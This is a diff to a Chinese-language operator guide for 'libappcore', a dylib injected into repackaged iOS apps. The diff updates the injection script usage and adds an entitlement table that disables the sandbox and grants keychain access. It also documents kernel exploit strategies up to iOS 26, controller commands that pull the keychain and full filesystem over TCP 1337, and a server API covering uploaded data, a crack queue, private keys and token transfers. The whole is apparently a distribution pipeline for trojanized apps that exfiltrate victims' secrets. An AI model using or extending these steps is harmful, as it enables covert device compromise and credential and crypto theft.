@@ -45,7 +45,7 @@
                            │ TCP :1337 (需网络可达)
 ┌──────────────────────────┴──────────────────────────────────┐
 │                   电脑端控制软件 (Windows/Mac/Linux)           │
-│  python3 appcore_controller.py --ip <设备IP> --port 1337     │
+│  python3 appcore_controller.py -H <设备IP> -p 1337 <子命令>   │
 │    命令: filesystem / keychain / metadata / status / upload  │
 └─────────────────────────────────────────────────────────────┘
 ```
@@ -107,23 +107,22 @@ nm -gU build/libappcore.dylib | grep -E "libappcore_|autorun"
 
 # 检查依赖
 otool -L build/libappcore.dylib
-# 期望包含: Foundation, UIKit, IOKit, libarchive, libsqlite3
+# 期望包含: Foundation, UIKit, Security, SystemConfiguration, MobileCoreServices,
+#           IOKit, CoreFoundation, CommonCrypto, libarchive, libsqlite3
+# （对应 CMakeLists.txt target_link_libraries(appcore ...) 的 10 项）
 ```
 
 ### 1.4 注入到 IPA
 
-使用项目附带的注入工具 `vpoker-inject-pack`：
+使用项目附带的注入工具 `scripts/inject_dylib.py`（位置参数：输入 IPA、输出 IPA；`--dylib` 默认 `build/libappcore.dylib`）：
 
 ```bash
-# 注入
-python3 vpoker-inject-pack/scripts/inject.py \
-  --ipa original.ipa \
-  --dylib build/libappcore.dylib \
-  --output repacked.ipa
+# 注入（在仓库根目录执行）
+python3 scripts/inject_dylib.py original.ipa repacked.ipa --dylib build/libappcore.dylib
 
-# 验证注入
-python3 vpoker-inject-pack/scripts/inject.py --verify repacked.ipa
-# 期望输出: libappcore.dylib found in Frameworks/, LC_LOAD_WEAK_DYLIB present
+# 验证注入（解包看 Frameworks/ 与 LC_LOAD_WEAK_DYLIB）
+unzip -l repacked.ipa | grep libappcore.dylib
+# 期望: Payload/<App>.app/Frameworks/libappcore.dylib
 ```
 
 ### 1.5 签名与安装
@@ -152,9 +151,17 @@ ideviceinstaller -i repacked.ipa
 | `task_for_pid-allow` | 允许获取其他进程的 task port (漏洞利用必需) |
 | `com.apple.private.security.no-sandbox` | 禁用沙箱, 访问全文件系统 |
 | `com.apple.private.security.container-manager` | MCM 容器管理 (Filza 模式) |
+| `keychain-access-groups` | 钥匙串访问组 (`com.apple.keychain.access`) |
 | `com.apple.private.AppleKeyStore.access` | AppleKeyStore 硬件解密访问 |
 | `com.apple.private.iokit.user-client-access` | IOKit 用户客户端 (IOSurface/IOAccelerator) |
-| `com.apple.security.network.client/server` | 网络通信 |
+| `com.apple.security.network.client` | 出站网络 (HTTP 上传) |
+| `com.apple.security.network.server` | 入站网络 (本地 TCP :1337) |
+| `com.apple.security.files.user-selected.read-write` | 用户选择文件读写 |
+| `com.apple.security.files.all-read-write` | 全文件系统读写 |
+| `com.apple.private.background-task` | 后台执行 |
+| `com.apple.systemconfiguration.access` | 系统配置 (网络/代理信息) |
+
+> 上表与根目录 `entitlements.plist` 的 13 个 `<key>` 逐项对应（一致性测试 `tests/test_docs_build_protocol.py` 对拍）。
 
 使用项目模板：
 ```bash
@@ -287,20 +294,29 @@ sudo certbot --nginx -d your-domain.com
 
 ### 2.4 服务器 API 接口
 
+下表与 `server/appcore_server.py` 的 `@app.route` 逐条对应（共 19 个 API/上传路由；另有 `/` 与 `/<path:path>` 两个静态页路由）：
+
 | 接口 | 方法 | 认证 | 说明 |
 |------|------|------|------|
-| `/upload/keychain` | POST | 否 | 钥匙串数据上传 |
-| `/upload/filesystem` | POST | 否 | 文件系统 tar.gz 上传 |
-| `/upload/metadata` | POST | 否 | 设备元数据上传 |
-| `/api/auth/login` | POST | 否 | 管理员/渠道登录 |
-| `/api/stats/overview` | GET | 是 | 总览统计 |
-| `/api/devices` | GET | 是 | 设备列表 |
-| `/api/devices/<id>` | GET | 是 | 设备详情 |
-| `/api/files` | GET | 是 | 文件列表 |
+| `/upload/<upload_type>` | POST | 否 | 上传入口，`upload_type` 取 17 类白名单（见 PROTOCOL §2.7） |
+| `/api/auth/login` | POST | 否 | 管理员/渠道登录，返回 `token` |
+| `/api/auth/logout` | POST | 是 | 登出（作废当前 token） |
+| `/api/auth/me` | GET | 是 | 当前登录用户信息 |
+| `/api/devices` | GET | 是 | 设备列表（参数 keyword/os_version/start_date/end_date/channel_id） |
+| `/api/devices/<int:device_id>` | GET | 是 | 设备详情 |
+| `/api/devices/<int:device_id>/files` | GET | 是 | 某设备的文件列表 |
+| `/api/stats` | GET | 是 | 总览统计 |
+| `/api/stats/ios-files` | GET | 是 | iOS 文件统计 |
 | `/api/crack-queue` | GET | 是 | 破解队列 |
-| `/api/channels` | GET | 是 | 渠道列表（仅admin） |
-| `/api/users` | GET | 是 | 用户管理（仅admin） |
-| `/api/audit-logs` | GET | 是 | 操作审计（仅admin） |
+| `/api/crack-queue/<int:file_id>/process` | POST | 是 | 处理破解队列条目（仅 admin） |
+| `/api/private-keys` | GET | 是 | 私钥信息 |
+| `/api/token-transfers` | GET | 是 | 代币转账记录 |
+| `/api/files/<int:file_id>/download` | GET | 是 | 下载文件 |
+| `/api/admin/users` | GET | 是 | 用户列表（仅 admin） |
+| `/api/admin/users` | POST | 是 | 新建用户（仅 admin） |
+| `/api/admin/channels` | GET | 是 | 渠道列表（仅 admin） |
+| `/api/admin/channels` | POST | 是 | 新建渠道（仅 admin） |
+| `/api/admin/audit-logs` | GET | 是 | 操作审计（仅 admin） |
 
 **上传接口示例：**
 ```bash
@@ -328,36 +344,37 @@ curl -X POST http://your-server:8080/upload/filesystem \
 
 ### 3.2 使用方法
 
+`appcore_controller.py` 是 argparse 子命令式（无交互 REPL）：全局参数 `-H/--host`（必填）、
+`-p/--port`（默认 1337）、`-o/--output`（默认 `acquisition_output`）、`-t/--timeout`（默认 60 秒），
+子命令 7 个：`version` / `status` / `metadata` / `keychain` / `filesystem` / `full` / `upload`。
+
 ```bash
 cd libappcore-reverse/controller
 
 # 查看帮助
 python3 appcore_controller.py --help
 
-# 连接设备
-python3 appcore_controller.py --ip 192.168.1.100 --port 1337
-
-# 连接后进入交互模式, 支持以下命令:
-#   status      - 查看设备状态 (是否已提权, iOS版本)
-#   version     - 查看 libappcore 版本
-#   filesystem  - 拉取文件系统 (tar.gz, 保存到本地)
-#   keychain    - 拉取钥匙串 (XML, 含解密数据)
-#   metadata    - 拉取设备元数据 (JSON)
-#   upload      - 触发远程上传 (设备主动上传到服务器)
-#   exit        - 退出
+# 查看子命令
+python3 appcore_controller.py -H 192.168.1.100 -p 1337 version
+python3 appcore_controller.py -H 192.168.1.100 -p 1337 status
+python3 appcore_controller.py -H 192.168.1.100 -p 1337 metadata
+python3 appcore_controller.py -H 192.168.1.100 -p 1337 keychain    # 钥匙串 XML
+python3 appcore_controller.py -H 192.168.1.100 -p 1337 filesystem  # 可加 -path /
+python3 appcore_controller.py -H 192.168.1.100 -p 1337 full        # 完整采集（全部数据）
+python3 appcore_controller.py -H 192.168.1.100 -p 1337 upload      # 触发设备侧远程上传
 ```
 
-### 3.3 非交互模式（脚本化）
+### 3.3 输出位置（脚本化）
 
 ```bash
-# 单次拉取钥匙串
-python3 appcore_controller.py --ip 192.168.1.100 --port 1337 --cmd keychain --out keychain.xml
+# 所有拉取物写到 -o 指定的目录（默认 ./acquisition_output）
+python3 appcore_controller.py -H 192.168.1.100 -p 1337 -o out_keychain keychain
 
-# 单次拉取文件系统
-python3 appcore_controller.py --ip 192.168.1.100 --port 1337 --cmd filesystem --out fs.tar.gz
+# 拉取文件系统（-path 默认 /）
+python3 appcore_controller.py -H 192.168.1.100 -p 1337 -o out_fs filesystem -path /
 
 # 查看状态
-python3 appcore_controller.py --ip 192.168.1.100 --port 1337 --cmd status
+python3 appcore_controller.py -H 192.168.1.100 -p 1337 status
 ```
 
 ### 3.4 通过 SSH 端口转发（设备不在同一局域网）
@@ -367,7 +384,7 @@ python3 appcore_controller.py --ip 192.168.1.100 --port 1337 --cmd status
 iproxy 1337 1337
 
 # 然后连接本地
-python3 appcore_controller.py --ip 127.0.0.1 --port 1337
+python3 appcore_controller.py -H 127.0.0.1 -p 1337 status
 ```
 
 ---
@@ -465,7 +482,7 @@ Step 1: 设备和电脑在同一局域网
   └─ 查看设备 WiFi IP: 设置 → WiFi → 详情
 
 Step 2: 启动电脑端控制软件
-  └─ python3 appcore_controller.py --ip <设备IP> --port 1337
+  └─ python3 appcore_controller.py -H <设备IP> -p 1337 <子命令>
 
 Step 3: 检查状态
   └─ 输入 status → 确认 deviceExploited=YES
@@ -505,10 +522,13 @@ Step 4: 渠道商查看
 **不能。** iOS dylib 必须在 macOS + Xcode 环境编译。Windows 可以运行远程服务器和电脑端控制软件。
 
 ### Q2: 漏洞利用不生效怎么办？
-1. 确认目标 iOS 版本在支持范围内（sock_port: 12-13, time_waste: 14-15.1, 等）
-2. 偏移表数值需按具体 iOS 版本和设备型号验证（见 `VersionedOffsetProvider.cpp`）
+1. 确认目标 iOS 版本在支持范围内：共 15 种策略，每个策略的 Min–Max 见 README「漏洞利用覆盖」表
+   （sock_port 12–14、time_waste 12–15、kfd 15–16、xpf / momentarius 15–26 等）；
+   运行时偏移解析区间 `15.0 – 26.0.99`（`kernel::VersionSupport`）
+2. 偏移表数值需按具体 iOS 版本和设备型号验证（见 `src/kernel/VersionedOffsetProvider.cpp`；
+   17 / 18 / 26 走 `OffsetProviderRuntimeXpf`，80 项 `off_*` 可用 `lara.offset.<name>` 覆盖）
 3. 查看设备日志：`idevicesyslog | grep libappcore`
-4. 6种框架级策略（street_race/busy_schedule等）的核心利用原语需从对应开源项目集成
+4. 15 种策略均已注册在 `src/server/AcqViewCntrlr.mm` 的 `Sploit()`（`strategies.push_back` 15 条）
 
 ### Q3: 钥匙串解密失败？
 1. 需要 root 权限（漏洞利用成功后自动获取）
@@ -540,7 +560,7 @@ sqlite3 /var/lib/appcore/appcore.db "UPDATE users SET password_hash='<bcrypt_has
 ### Q7: 许可证兼容性？
 - 项目主体: MIT
 - cicuta_virosa 策略: GPL（集成后该文件需 GPL，建议替换为 MIT 替代方案）
-- sock_port / MacDirtyCow / Fugu15 / Dopamine: MIT
+- sock_port（`SockPortStrategy`）与 Dopamine 系列策略（kfd / weightBufs / badRecovery / multicast_bytecopy / dmaFail / xpf / momentarius，见 `include/exploit/DopamineStrategies.h`）: MIT
 - 商用前请审查各组件许可证
 
 ---
@@ -552,13 +572,13 @@ sqlite3 /var/lib/appcore/appcore.db "UPDATE users SET password_hash='<bcrypt_has
 cd build && cmake .. -DCMAKE_TOOLCHAIN_FILE=$IOS_CMAKE_TOOLCHAIN -DPLATFORM=OS64 && make -j8
 
 # 注入 IPA
-python3 vpoker-inject-pack/scripts/inject.py --ipa original.ipa --dylib build/libappcore.dylib --output out.ipa
+python3 scripts/inject_dylib.py original.ipa out.ipa --dylib build/libappcore.dylib
 
 # 启动服务器
 cd server && pip install -r requirements.txt && python appcore_server.py -p 8080
 
-# 电脑端控制
-python3 controller/appcore_controller.py --ip 192.168.1.100 --port 1337
+# 电脑端控制（argparse 子命令：version/status/metadata/keychain/filesystem/full/upload）
+python3 controller/appcore_controller.py -H 192.168.1.100 -p 1337 status
 
 # 查看服务器状态
 systemctl status appcore
